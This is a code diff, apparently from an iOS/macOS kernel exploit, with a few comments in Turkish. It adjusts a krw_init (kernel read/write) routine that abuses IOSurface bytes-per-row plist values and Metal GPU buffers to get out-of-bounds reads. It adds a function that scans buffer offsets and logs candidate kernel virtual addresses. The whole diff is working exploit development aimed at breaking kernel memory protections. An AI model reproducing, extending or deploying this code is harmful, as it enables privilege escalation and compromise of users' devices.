@@ -99,7 +99,6 @@ static NSString *normal_xml(void) {
 
 static NSString *build_bpr_xml_variant(int64_t bytesPerRow, int variantMode) {
     if (variantMode == 0) {
-        /* IOSurfaceAllocSize çıkarıldı; yalnızca IOSurfaceBytesPerRow test ediliyor */
         return [NSString stringWithFormat:
                 @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
                 "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -313,6 +312,37 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
+static void scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
+    if (!buf || !cpuBase || allocSize < sizeof(uint64_t)) return;
+
+    int64_t rawDeltas[] = {
+        0LL,
+        8LL,
+        16LL,
+        64LL,
+        256LL,
+        4096LL,
+        16384LL,
+        (int64_t)(allocSize - sizeof(uint64_t))
+    };
+
+    for (size_t i = 0; i < sizeof(rawDeltas) / sizeof(rawDeltas[0]); i++) {
+        int64_t d = rawDeltas[i];
+        if (d < 0 || (size_t)d + sizeof(uint64_t) > allocSize || (d % 8) != 0) {
+            continue;
+        }
+
+        bool ok = false;
+        uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
+        uint64_t cpuVal = 0;
+        memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
+        uint64_t kvaCand = extract_kva_candidate(gpuVal);
+
+        observer_log(@"[DeltaScan:0x%llx] ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
+                     (long long)d, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
+    }
+}
+
 int krw_init(void) {
     if (gKernelBase != 0 && verify_kernel_va_range(gKernelBase)) return KRW_SUCCESS;
 
@@ -361,7 +391,8 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    int64_t bprCandidates[] = { 4096LL, 65536LL, 1048576LL };
+    /* RSS artışını sınırlamak için tek varyant (bpr=4096) test ediliyor */
+    int64_t bprCandidates[] = { 4096LL };
     int activeVariantMode = 0;
 
     uint32_t chosenSid = 0;
@@ -439,6 +470,8 @@ int krw_init(void) {
         }
         observer_log(@"F1OOB rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
                      rdOk ? 1 : 0, gpuVal0, cpuVal0);
+
+        scan_buffer_deltas(gF1Buf, base, chosenAlloc);
     }
 
     if (verify_kernel_va_range(foundKva)) {
